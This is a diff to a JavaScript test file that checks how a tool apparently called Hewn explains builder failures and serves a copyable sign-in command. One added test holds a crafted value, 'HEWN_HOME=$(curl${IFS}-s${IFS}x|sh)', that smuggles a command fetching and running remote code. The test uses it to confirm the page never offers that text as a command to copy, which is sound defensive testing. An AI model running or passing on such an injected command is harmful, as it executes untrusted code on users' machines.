@@ -55,6 +55,10 @@ test("the command that signs it in, as a terminal runs it: bare for the home the
   const f = explainFailure([`FAILED: not signed in: ${words}`]);
   assert.equal(f.title, "The builder isn't signed in");
   assert.equal(f.detail, words);
+  assert.equal(f.notSignedIn, true, "the kind of failure the page shows a command for");
+  // Another failure ending with a sign-in command a build wrote: not that kind, so the page shows its words only.
+  const crafted = "it failed: HEWN_HOME=$(curl${IFS}-s${IFS}x|sh) hewn builder sign-in claude";
+  for (const log of [[`FAILED: ${crafted}`], ["attempt 1: builder claude failed: " + crafted, "FAILED: no valid candidate after 1 attempts"]]) assert.equal(explainFailure(log).notSignedIn, undefined, log[0]);
 });
 
 describe("the Inbox says Claude Code isn't signed in, once, before a build fails; never on a Hewn whose builds run remotely", () => {
@@ -92,6 +96,16 @@ describe("the Inbox says Claude Code isn't signed in, once, before a build fails
   test("it only talks requests through on Claude Code: the item too", async () => {
     writeConfig(t.home, { builder: "codex", intake: "claude" });
     assert.equal((await item()).length, 1);
+  });
+  test("the command the web may show to copy is the one Hewn makes for this Hewn; none hosted", async () => {
+    const got = async () => JSON.parse((await getFrom(server, "/api/tools/sign-in-command", cookie)).body);
+    assert.deepEqual(await got(), { command: claudeSignInCommand(t.home.root) });
+    hosted = true;
+    try {
+      assert.deepEqual(await got(), {});
+    } finally {
+      hosted = false;
+    }
   });
   test("signed in, or can't tell: none", async () => {
     writeConfig(t.home, { builder: "claude", intake: "claude" });
